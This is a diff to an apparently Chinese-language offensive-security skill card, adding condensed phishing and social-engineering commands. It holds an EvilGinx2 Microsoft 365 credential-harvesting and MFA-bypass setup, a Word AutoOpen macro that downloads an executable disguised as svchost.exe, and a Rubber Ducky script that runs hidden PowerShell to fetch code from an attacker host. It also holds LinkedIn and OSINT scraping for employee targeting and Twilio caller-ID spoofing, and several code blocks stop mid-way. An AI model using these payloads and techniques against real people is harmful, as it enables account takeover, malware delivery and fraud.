@@ -244,6 +244,126 @@ for t in $(cat tokens.txt); do echo "$t" | cut -d. -f2 | base64 -d 2>/dev/null |
 - 认证流程要按状态迁移拆开看：`POST /api/login`（发 pre-MFA cookie）→ `GET /mfa/challenge` → `POST /api/mfa/verify`（发正式票）→ `GET /dashboard` → `POST /api/change-password`；逐段问「能不能跳过中间那步」「同一 payload 能不能用两次」「并发下是否幂等」。
 - 判据：单点绕过（仍需密码）= High；配合密码 oracle 或 cookie 窃取 = Critical；`/api/me` 回吐明文 `backup_codes` 这类是信息泄露升链，按 ATO 记。**新增 MFA 设备时不要求重新认证，本身就是一条发现**，不要写成"MFA 正常"。
 
+### 补充：offensive-phishing 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-phishing/SKILL.md`（19361 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Credential Harvesting with MFA Bypass**
+
+```bash
+# Install EvilGinx2
+git clone https://github.com/kgretzky/evilginx2.git
+cd evilginx2
+make
+
+# Configure and run
+./evilginx2 -p phishlets/
+
+# Inside the EvilGinx2 console:
+config domain targetcorp-portal.com
+config ipv4 203.0.113.50
+
+# Load the Microsoft 365 phishlet
+phishlets hostname o365 login.targetcorp-portal.com
+phishlets enable o365
+```
+
+**Spear Phishing and Pretext Development**
+
+```bash
+# Gather target intelligence
+# LinkedIn scraping for org chart and role identification
+theHarvester -d targetcorp.com -b linkedin
+
+# Email format enumeration
+python3 -c "
+# Common email formats to test
+import itertools
+first = 'john'
+last = 'smith'
+domain = 'targetcorp.com'
+formats = [
+    f'{first}.{last}@{domain}',
+```
+
+**Payload Delivery Vectors**
+
+```vba
+' Basic macro payload -- download and execute
+' Place in ThisDocument or Auto_Open module
+Sub AutoOpen()
+    Dim url As String
+    Dim path As String
+    url = "https://cdn.targetcorp-portal.com/update.exe"
+    path = Environ("TEMP") & "\svchost.exe"
+
+    Dim xhr As Object
+    Set xhr = CreateObject("MSXML2.XMLHTTP")
+    xhr.Open "GET", url, False
+    xhr.send
+
+    Dim stream As Object
+```
+
+### 补充：offensive-social-engineering 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-social-engineering/SKILL.md`（22933 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**USB Drop Attacks**
+
+```text
+# DuckyScript payload -- reverse shell via PowerShell
+# Saved as inject.bin on the Rubber Ducky microSD
+
+DELAY 1000
+GUI r
+DELAY 500
+STRING powershell -w hidden -ep bypass -c "IEX((New-Object Net.WebClient).DownloadString('https://cdn.attacker.com/shell.ps1'))"
+ENTER
+DELAY 100
+```
+
+**OSINT for Targeting**
+
+```bash
+# LinkedIn scraping for employee enumeration
+# Use linkedin2username for email format derivation
+python3 linkedin2username.py -u user@email.com -c "TargetCorp" -s 1000
+
+# theHarvester for multi-source OSINT
+theHarvester -d targetcorp.com -b all -l 500
+
+# Recon-ng for structured intelligence gathering
+recon-ng
+[recon-ng] > marketplace install all
+[recon-ng] > modules load recon/companies-contacts/bing_linkedin_cache
+[recon-ng] > options set SOURCE "TargetCorp"
+[recon-ng] > run
+
+# CrossLinked for LinkedIn enumeration without API
+```
+
+**Vishing (Voice Phishing)**
+
+```bash
+# Option 1: Twilio for caller ID manipulation
+# Register a Twilio account and purchase a local number
+
+pip install twilio
+
+python3 <<'PYEOF'
+from twilio.rest import Client
+
+account_sid = "ACXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX"
+auth_token = "your_auth_token"
+client = Client(account_sid, auth_token)
+
+# Place a call with spoofed caller ID
+call = client.calls.create(
+    to="+1XXXXXXXXXX",        # Target number
+    from_="+1XXXXXXXXXX",     # Your Twilio number (displayed)
+```
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给哪张卡 |
